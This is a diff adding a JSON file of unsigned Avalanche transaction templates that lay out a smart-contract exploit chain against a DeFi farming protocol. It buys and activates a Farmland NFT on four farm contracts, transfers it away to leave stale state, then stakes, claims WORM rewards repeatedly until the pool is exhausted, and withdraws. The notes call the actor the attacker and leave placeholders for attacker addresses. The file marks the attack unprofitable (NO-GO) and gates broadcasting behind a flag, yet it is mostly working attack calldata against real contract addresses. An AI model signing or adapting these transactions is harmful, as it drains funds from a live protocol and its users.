@@ -1,0 +1,104 @@
+{
+ "note": "Unsigned transaction templates. Forge scripts are authoritative. Nonces unset. Placeholders <ATTACKER_64HEX>/<SECOND_ADDRESS_64HEX> must be filled. Bind only if override NO-GO explicitly with CONFIRM_BROADCAST=YES.",
+ "transactions": [
+  {
+   "phase": "prime_1_buy",
+   "chainId": 43114,
+   "to": "0x00f5D01D86008D14d04E29EFe88DffC75a9cAc47",
+   "value_wei": "500000000000000000",
+   "gas_limit": "200000",
+   "data": "0x2d296bf10000000000000000000000000000000000000000000000000000000000000285",
+   "note": "Example cheapest active listing id 645 at 0.5 AVAX (pin 104427915 scan; 667 listings, min 0.5 AVAX). Replace FARM_ID with any live forSale listing; 6% royalty included in msg.value."
+  },
+  {
+   "phase": "prime_2_activate",
+   "chainId": 43114,
+   "to": "0x85fdcA3741395B7F9faa70Bf7cc40f4AC89127FF",
+   "value_wei": "0",
+   "gas_limit": "120000",
+   "data": "0x8219e3ce0000000000000000000000000000000000000000000000000000000000000285",
+   "note": "activateFarm(645) on wormLP while attacker owns Farmland; sets activeFarm[attacker]=645"
+  },
+  {
+   "phase": "prime_2_activate",
+   "chainId": 43114,
+   "to": "0xA268bb74031aa9De6E8cfca89709884646eb938f",
+   "value_wei": "0",
+   "gas_limit": "120000",
+   "data": "0x8219e3ce0000000000000000000000000000000000000000000000000000000000000285",
+   "note": "activateFarm(645) on feedDual while attacker owns Farmland; sets activeFarm[attacker]=645"
+  },
+  {
+   "phase": "prime_2_activate",
+   "chainId": 43114,
+   "to": "0x8a9a93D2deA7DEc5340DE4CdAFffb57a398E488b",
+   "value_wei": "0",
+   "gas_limit": "120000",
+   "data": "0x8219e3ce0000000000000000000000000000000000000000000000000000000000000285",
+   "note": "activateFarm(645) on fertDual while attacker owns Farmland; sets activeFarm[attacker]=645"
+  },
+  {
+   "phase": "prime_2_activate",
+   "chainId": 43114,
+   "to": "0x93c4F221Fb34483b6CA823B5DA40552bFb01c76B",
+   "value_wei": "0",
+   "gas_limit": "120000",
+   "data": "0x8219e3ce0000000000000000000000000000000000000000000000000000000000000285",
+   "note": "activateFarm(645) on wormDual while attacker owns Farmland; sets activeFarm[attacker]=645"
+  },
+  {
+   "phase": "prime_3_transfer",
+   "chainId": 43114,
+   "to": "0x00f5D01D86008D14d04E29EFe88DffC75a9cAc47",
+   "value_wei": "0",
+   "gas_limit": "120000",
+   "data": "0x23b872dd<ATTACKER_64HEX><SECOND_ADDRESS_64HEX>0000000000000000000000000000000000000000000000000000000000000285",
+   "note": "transfer Farmland to SECOND_ADDRESS; activeFarm stays 645 (stale) on all four farms"
+  },
+  {
+   "phase": "stake_1_approve",
+   "chainId": 43114,
+   "to": "0x10866fE002e9fcFD3f9Be92B6521Cdb4A9f8378b",
+   "value_wei": "0",
+   "gas_limit": "80000",
+   "data": "0x095ea7b300000000000000000000000093c4f221fb34483b6ca823b5da40552bfb01c76b0000000000000000000000000000000000000000000000dda6190633ed1af6a5",
+   "note": "Example: approve wormDual farm for 10% of wormAvaxJLP supply; use LP_AMOUNT env"
+  },
+  {
+   "phase": "stake_2_staking",
+   "chainId": 43114,
+   "to": "0x93c4F221Fb34483b6CA823B5DA40552bFb01c76B",
+   "value_wei": "0",
+   "gas_limit": "220000",
+   "data": "0x1dbb2a220000000000000000000000000000000000000000000000dda6190633ed1af6a5",
+   "note": "Example staking(4088699044594615776933) after activeFarm stale; fallback sets baseFarm.sinceTs=now"
+  },
+  {
+   "phase": "claim_1",
+   "chainId": 43114,
+   "to": "0x93c4F221Fb34483b6CA823B5DA40552bFb01c76B",
+   "value_wei": "0",
+   "gas_limit": "220000",
+   "data": "0xb88a802f",
+   "note": "Repeat until WORM balance exhausted; each call pays 50e18 WORM and leaves baseFarm.sinceTs unchanged (projection stays 50e18). NO-GO: each call loses ~$0.015 net."
+  },
+  {
+   "phase": "claim_2",
+   "chainId": 43114,
+   "to": "0x93c4F221Fb34483b6CA823B5DA40552bFb01c76B",
+   "value_wei": "0",
+   "gas_limit": "220000",
+   "data": "0xb88a802f",
+   "note": "Repeat until WORM balance exhausted; each call pays 50e18 WORM and leaves baseFarm.sinceTs unchanged (projection stays 50e18). NO-GO: each call loses ~$0.015 net."
+  },
+  {
+   "phase": "withdraw",
+   "chainId": 43114,
+   "to": "0x93c4F221Fb34483b6CA823B5DA40552bFb01c76B",
+   "value_wei": "0",
+   "gas_limit": "220000",
+   "data": "0x2e1a7d4d0000000000000000000000000000000000000000000000dda6190633ed1af6a5",
+   "note": "Recover staked LP principal after claims"
+  }
+ ]
+}
